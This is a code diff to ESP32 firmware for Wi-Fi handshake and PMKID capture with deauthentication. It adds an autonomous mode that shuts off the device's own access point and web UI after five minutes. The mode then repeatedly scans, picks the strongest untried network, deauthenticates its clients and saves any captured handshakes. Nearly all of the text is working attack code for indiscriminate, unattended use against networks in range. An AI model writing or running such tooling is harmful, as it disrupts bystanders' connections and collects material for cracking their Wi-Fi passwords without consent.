@@ -1,6 +1,6 @@
 // ESP32-C3 / C6 / S3 / C5: 802.11 handshake/PMKID capture + deauth + LittleFS pcap + web UI
 // Standalone: AP only, no home network needed. Serial (USB) control:
-//   help | scan | cap <bssid> <ch> [sec] | stop | status | s | ap [1..13] | ls | rm <file>
+//   help | scan | cap <bssid> <ch> [sec] | stop | status | s | ap [1..13] | auto <sec> | auto off | ls | rm <file>
 // Build/flash: build.ps1 / flash.ps1 (see README.md). Link flag -Wl,-z,muldefs is required
 // for raw tx/deauth on core 3.x, otherwise esp_wifi_80211_tx returns 258.
 
@@ -44,6 +44,15 @@ static uint32_t capDur = 60;
 static uint8_t pendingBssid[6];
 static uint8_t pendingCh = 1;
 static uint32_t pendingDur = 60;
+
+// Autonomous mode: AP/web stay up for a 5 min grace period, then strongest AP first.
+static uint16_t autoDur = 60;
+static bool autoMode = false;
+static bool autoApOff = false;
+static uint32_t autoEnableMs = 0;
+static uint8_t autoState = 0;
+static uint32_t autoNextAt = 0;
+static uint8_t autoTriedCount = 0;
 
 static File pcap;
 static char curFile[84] = {0};
@@ -298,7 +307,9 @@ static void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
 }
 
 static esp_err_t rawTx(const uint8_t* f, int len) {
-  return esp_wifi_80211_tx(WIFI_IF_AP, f, len, false);
+  // Auto mode turns softAP off, so the STA interface is the only one left for raw tx.
+  wifi_interface_t ifx = (WiFi.getMode() & WIFI_MODE_AP) ? WIFI_IF_AP : WIFI_IF_STA;
+  return esp_wifi_80211_tx(ifx, f, len, false);
 }
 
 static void sendDeauth(const uint8_t* sta) {
@@ -545,7 +556,7 @@ static bool startCapture(const uint8_t* bssid, uint8_t ch, uint32_t dur) {
   esp_err_t getErr = chErr;
   if (chErr != ESP_OK || actualCh != ch) {
     // softAP clients block channel switching; drop them so the AP can move
-    esp_wifi_deauth_sta(0);
+    if (WiFi.getMode() & WIFI_MODE_AP) esp_wifi_deauth_sta(0);
     delay(60);
     for (int i = 0; i < 5; i++) {
       chErr = esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
@@ -671,6 +682,225 @@ static bool validBssid(const uint8_t* m) {
   return false;
 }
 
+// ---- Autonomous mode (Pwnagotchi-like): scan, attack strongest AP, bounded by autoDur ----
+static const uint32_t AUTO_AP_GRACE_MS = 5UL * 60UL * 1000UL;
+static const uint8_t AUTO_DUR_MIN = 10;
+static const uint16_t AUTO_DUR_MAX = 600;
+static const uint8_t AUTO_CAND_MAX = 32;
+static const uint8_t AUTO_TRIED_MAX = 32;
+
+struct AutoCand {
+  uint8_t bssid[6];
+  uint8_t ch;
+  int16_t rssi;
+  char ssid[33];
+};
+static AutoCand autoCands[AUTO_CAND_MAX];
+static uint8_t autoTried[AUTO_TRIED_MAX][6];
+
+static bool autoIsTried(const uint8_t* b) {
+  for (uint8_t i = 0; i < autoTriedCount; i++)
+    if (memcmp(autoTried[i], b, 6) == 0) return true;
+  return false;
+}
+
+static void autoMarkTried(const uint8_t* b) {
+  if (autoTriedCount >= AUTO_TRIED_MAX) autoTriedCount = 0;
+  memcpy(autoTried[autoTriedCount++], b, 6);
+}
+
+// Skip APs that already have a valid pcap (no _nowork suffix) in LittleFS.
+static bool hasGoodPcap(const uint8_t* bssid) {
+  char pat[16];
+  snprintf(pat, sizeof(pat), "_%02x%02x%02x%02x%02x%02x_",
+           bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5]);
+  File root = LittleFS.open("/");
+  if (!root) return false;
+  bool found = false;
+  File f = root.openNextFile();
+  while (f) {
+    if (!f.isDirectory()) {
+      String n = f.name();
+      if (n.endsWith(".pcap") && !n.endsWith("_nowork.pcap") && n.indexOf(pat) >= 0) {
+        found = true;
+        break;
+      }
+    }
+    f = root.openNextFile();
+  }
+  root.close();
+  return found;
+}
+
+static void rememberNet(const uint8_t* bssid, const char* ssid) {
+  for (uint8_t i = 0; i < scCount; i++) {
+    if (memcmp(scBssid[i], bssid, 6) == 0) {
+      strncpy(scSsid[i], ssid, 32);
+      scSsid[i][32] = 0;
+      return;
+    }
+  }
+  uint8_t slot = scCount < SCAN_CACHE ? scCount++ : 0;
+  memcpy(scBssid[slot], bssid, 6);
+  strncpy(scSsid[slot], ssid, 32);
+  scSsid[slot][32] = 0;
+}
+
+static uint32_t autoLeftSec() {
+  if (!autoMode || autoApOff) return 0;
+  uint32_t elapsed = (millis() - autoEnableMs) / 1000;
+  uint32_t total = AUTO_AP_GRACE_MS / 1000;
+  return elapsed >= total ? 0 : total - elapsed;
+}
+
+static void autoDropNoWork() {
+  if (haveFile && curFile[0] && strstr(curFile, "_nowork.pcap")) {
+    LittleFS.remove(curFile);
+    Serial.printf("[auto] nowork deleted %s\n", curFile);
+    haveFile = false;
+    curFile[0] = 0;
+  }
+}
+
+static void autoEnable(uint16_t dur) {
+  if (dur < AUTO_DUR_MIN) dur = AUTO_DUR_MIN;
+  if (dur > AUTO_DUR_MAX) dur = AUTO_DUR_MAX;
+  autoDur = dur;
+  if (!autoMode) {
+    if (capturing) {
+      stopCapture();
+      autoDropNoWork();
+    }
+    pendingStart = false;
+    autoMode = true;
+    autoApOff = false;
+    autoEnableMs = millis();
+    autoState = 0;
+    autoTriedCount = 0;
+    autoNextAt = 0;
+    Serial.printf("[auto] enabled dur=%us, AP+web off in %lus (serial: auto off)\n",
+                  (unsigned)autoDur, (unsigned long)(AUTO_AP_GRACE_MS / 1000));
+  } else {
+    Serial.printf("[auto] dur=%us left=%lus\n", (unsigned)autoDur, (unsigned long)autoLeftSec());
+  }
+}
+
+static void autoDisable() {
+  if (!autoMode) return;
+  if (capturing) {
+    stopCapture();
+    autoDropNoWork();
+  }
+  bool wasActive = autoApOff;
+  autoMode = false;
+  autoApOff = false;
+  autoState = 0;
+  autoTriedCount = 0;
+  if (wasActive) {
+    WiFi.mode(WIFI_AP_STA);
+    WiFi.setSleep(false);
+    WiFi.softAP(AP_SSID, AP_PASS, apChannel, 0, 4);
+    esp_wifi_set_channel(apChannel, WIFI_SECOND_CHAN_NONE);
+    Serial.printf("[auto] off, AP restored ch=%u\n", apChannel);
+  } else {
+    Serial.println("[auto] off");
+  }
+}
+
+static void autoEnterActive() {
+  if (capturing) {
+    stopCapture();
+    autoDropNoWork();
+  }
+  pendingStart = false;
+  pendingApCh = 0;
+  autoApOff = true;
+  autoState = 0;
+  autoTriedCount = 0;
+  autoNextAt = 0;
+  esp_wifi_set_promiscuous(false);
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  WiFi.setSleep(false);
+  Serial.printf("[auto] AP off, scanning (attack %us/AP)\n", (unsigned)autoDur);
+}
+
+static void autoScanAndStart() {
+  int n = WiFi.scanNetworks(false, true, false, 200);
+  if (n < 0) {
+    Serial.printf("[auto] scan failed %d\n", n);
+    autoNextAt = millis() + 3000;
+    return;
+  }
+  cacheScan(n);
+  int count = 0;
+  for (int i = 0; i < n && count < AUTO_CAND_MAX; i++) {
+    const uint8_t* b = WiFi.BSSID(i);
+    int ch = WiFi.channel(i);
+    if (!b || !validBssid(b) || ch < 1 || ch > 13) continue;
+    if (autoIsTried(b) || hasGoodPcap(b)) continue;
+    AutoCand& c = autoCands[count++];
+    memcpy(c.bssid, b, 6);
+    c.ch = (uint8_t)ch;
+    c.rssi = (int16_t)WiFi.RSSI(i);
+    String ss = WiFi.SSID(i);
+    strncpy(c.ssid, ss.c_str(), 32);
+    c.ssid[32] = 0;
+  }
+  WiFi.scanDelete();
+  if (!count) {
+    if (autoTriedCount) Serial.printf("[auto] round done (%d APs), rescan\n", n);
+    autoTriedCount = 0;
+    autoNextAt = millis() + 2000;
+    return;
+  }
+  int best = 0;
+  for (int i = 1; i < count; i++)
+    if (autoCands[i].rssi > autoCands[best].rssi) best = i;
+  AutoCand& c = autoCands[best];
+  autoMarkTried(c.bssid);
+  rememberNet(c.bssid, c.ssid);
+  char ss[33];
+  translitText(c.ssid, ss, 32);
+  Serial.printf("[auto] target %02x:%02x:%02x:%02x:%02x:%02x ch%u rssi=%d %s\n",
+                c.bssid[0], c.bssid[1], c.bssid[2], c.bssid[3], c.bssid[4], c.bssid[5],
+                (unsigned)c.ch, (int)c.rssi, ss[0] ? ss : "<hidden>");
+  if (!startCapture(c.bssid, c.ch, autoDur)) {
+    Serial.printf("[auto] start failed err=%s\n", capErr);
+    if (!strcmp(capErr, "storage")) {
+      Serial.println("[auto] storage full, stopping auto");
+      autoDisable();
+    } else {
+      autoNextAt = millis() + 500;
+    }
+    return;
+  }
+  autoState = 1;
+}
+
+static void autoStep() {
+  if (!autoMode) return;
+  if (!autoApOff) {
+    if ((uint32_t)(millis() - autoEnableMs) >= AUTO_AP_GRACE_MS) autoEnterActive();
+    return;
+  }
+  if (capturing) return;
+  if (autoState == 1) {
+    autoState = 0;
+    if (complete && haveFile) {
+      Serial.printf("[auto] handshake saved %s\n", curFile);
+    } else {
+      autoDropNoWork();
+      if (!haveFile) Serial.println("[auto] attack failed, nothing saved");
+    }
+    autoNextAt = millis() + 200;
+    return;
+  }
+  if ((int32_t)(millis() - autoNextAt) < 0) return;
+  autoScanAndStart();
+}
+
 // Active capture file is not listed until finalised: its on-flash size is stale while open.
 static bool isActiveFile(const String& n) {
   if (!capturing || !curFile[0]) return false;
@@ -706,7 +936,7 @@ static void handleRoot() {
 }
 
 static void handleScan() {
-  if (capturing || pendingStart) {
+  if (capturing || pendingStart || autoMode) {
     sendText(409, "application/json", "{\"err\":\"busy\"}");
     return;
   }
@@ -730,7 +960,7 @@ static void handleScan() {
 }
 
 static void handleAp() {
-  if (capturing || pendingStart) {
+  if (capturing || pendingStart || autoMode) {
     sendText(409, "application/json", "{\"err\":\"busy\"}");
     return;
   }
@@ -748,6 +978,10 @@ static void handleStatus() {
   j += "\"cap\":" + String(capturing ? 1 : 0);
   j += ",\"ch\":" + String(capturing ? tChannel : apChannel);
   j += ",\"ap\":" + String(apChannel);
+  j += ",\"auto\":" + String(autoMode ? 1 : 0);
+  j += ",\"autoDur\":" + String(autoDur);
+  j += ",\"autoLeft\":" + String((unsigned long)autoLeftSec());
+  j += ",\"apOn\":" + String((WiFi.getMode() & WIFI_MODE_AP) ? 1 : 0);
   j += ",\"n\":" + String((unsigned long)framesWritten);
   j += ",\"m1\":" + String(haveM1 ? 1 : 0);
   j += ",\"m2\":" + String(haveM2 ? 1 : 0);
@@ -789,7 +1023,7 @@ static void handleFiles() {
 }
 
 static void handleCapture() {
-  if (capturing || pendingStart) {
+  if (capturing || pendingStart || autoMode) {
     sendText(409, "application/json", "{\"err\":\"busy\"}");
     return;
   }
@@ -814,6 +1048,24 @@ static void handleCapture() {
 static void handleStop() {
   sendText(200, "application/json", "{\"ok\":1}");
   stopCapture();
+}
+
+static void handleAuto() {
+  if (server.hasArg("off")) {
+    bool was = autoMode;
+    autoDisable();
+    sendText(200, "application/json", was ? "{\"ok\":1}" : "{\"ok\":1,\"err\":\"off\"}");
+    return;
+  }
+  if (capturing || pendingStart) {
+    sendText(409, "application/json", "{\"err\":\"busy\"}");
+    return;
+  }
+  int dur = server.hasArg("dur") ? server.arg("dur").toInt() : autoDur;
+  if (dur < AUTO_DUR_MIN) dur = AUTO_DUR_MIN;
+  if (dur > AUTO_DUR_MAX) dur = AUTO_DUR_MAX;
+  sendText(200, "application/json", "{\"ok\":1,\"dur\":" + String(dur) + "}");
+  autoEnable((uint16_t)dur);
 }
 
 static void handleDownload() {
@@ -866,8 +1118,10 @@ static void serialStatus() {
     uint32_t used = (millis() - capStart) / 1000;
     left = used >= capDur ? 0 : capDur - used;
   }
-  Serial.printf("cap=%d ch=%u ap=%u frames=%lu m1=%d m2=%d m3=%d m4=%d pmkid=%d tx=%d left=%lu file=%s free=%lu\n",
-                capturing ? 1 : 0, capturing ? tChannel : apChannel, apChannel, (unsigned long)framesWritten,
+  Serial.printf("cap=%d ch=%u ap=%u auto=%d autoDur=%u autoLeft=%lu apOn=%d frames=%lu m1=%d m2=%d m3=%d m4=%d pmkid=%d tx=%d left=%lu file=%s free=%lu\n",
+                capturing ? 1 : 0, capturing ? tChannel : apChannel, apChannel,
+                autoMode ? 1 : 0, (unsigned)autoDur, (unsigned long)autoLeftSec(),
+                (WiFi.getMode() & WIFI_MODE_AP) ? 1 : 0, (unsigned long)framesWritten,
                 (int)haveM1, (int)haveM2, (int)haveM3, (int)haveM4, (int)havePmkid,
                 (int)lastTxErr, (unsigned long)left, haveFile ? curFile : "-",
                 (unsigned long)(LittleFS.totalBytes() - LittleFS.usedBytes()));
@@ -882,10 +1136,11 @@ static void serialCmd(char* line) {
     Serial.println("stop                    stop capture");
     Serial.println("status | s              capture state");
     Serial.println("ap [1..13]              set/list Wi-Fi AP channel");
+    Serial.println("auto <sec> | auto off   autonomous capture (AP+web off after 5 min)");
     Serial.println("ls                      pcap files (download via http://192.168.4.1)");
     Serial.println("rm <file>               delete pcap");
   } else if (!strcmp(op, "scan")) {
-    if (capturing || pendingStart) { Serial.println("busy"); return; }
+    if (capturing || pendingStart || autoMode) { Serial.println("busy"); return; }
     int n = WiFi.scanNetworks(false, true, false, 200);
     if (n < 0) n = 0;
     Serial.printf("found %d\n", n);
@@ -898,15 +1153,30 @@ static void serialCmd(char* line) {
     WiFi.scanDelete();
     esp_wifi_set_channel(apChannel, WIFI_SECOND_CHAN_NONE);
   } else if (!strcmp(op, "ap")) {
-    if (capturing || pendingStart) { Serial.println("busy"); return; }
+    if (capturing || pendingStart || autoMode) { Serial.println("busy"); return; }
     char* chs = strtok(NULL, " \t");
     if (!chs) { Serial.printf("ap channel %u\n", apChannel); return; }
     int ch = atoi(chs);
     if (ch < 1 || ch > 13) { Serial.println("usage: ap [1..13]"); return; }
     if (moveAp((uint8_t)ch)) Serial.println("ap ok (clients dropped, reconnect)");
     else Serial.println("ap channel failed");
+  } else if (!strcmp(op, "auto")) {
+    char* arg = strtok(NULL, " \t");
+    if (!arg) {
+      Serial.printf("auto=%d dur=%us left=%lus apOn=%d\n", autoMode ? 1 : 0, (unsigned)autoDur,
+                    (unsigned long)autoLeftSec(), (WiFi.getMode() & WIFI_MODE_AP) ? 1 : 0);
+      return;
+    }
+    if (!strcmp(arg, "off")) {
+      autoDisable();
+      return;
+    }
+    int dur = atoi(arg);
+    if (dur < AUTO_DUR_MIN) dur = AUTO_DUR_MIN;
+    if (dur > AUTO_DUR_MAX) dur = AUTO_DUR_MAX;
+    autoEnable((uint16_t)dur);
   } else if (!strcmp(op, "cap")) {
-    if (capturing || pendingStart) { Serial.println("busy"); return; }
+    if (capturing || pendingStart || autoMode) { Serial.println("busy"); return; }
     char* mac = strtok(NULL, " \t");
     char* chs = strtok(NULL, " \t");
     char* ds = strtok(NULL, " \t");
@@ -1025,6 +1295,7 @@ void setup() {
   server.on("/capture", handleCapture);
   server.on("/stop", handleStop);
   server.on("/ap", handleAp);
+  server.on("/auto", handleAuto);
   server.on("/status", handleStatus);
   server.on("/files", handleFiles);
   server.on("/download", handleDownload);
@@ -1032,7 +1303,7 @@ void setup() {
   server.begin();
 
   Serial.printf("AP %s pass %s  http://%s\n", AP_SSID, AP_PASS, WiFi.softAPIP().toString().c_str());
-  Serial.println("serial: help | scan | cap <bssid> <ch> [sec] | stop | status | s | ap [1..13] | ls | rm <file>");
+  Serial.println("serial: help | scan | cap <bssid> <ch> [sec] | stop | status | s | ap [1..13] | auto <sec> | auto off | ls | rm <file>");
 }
 
 void loop() {
@@ -1065,4 +1336,6 @@ void loop() {
       deauthBurst();
     }
   }
+
+  autoStep();
 }
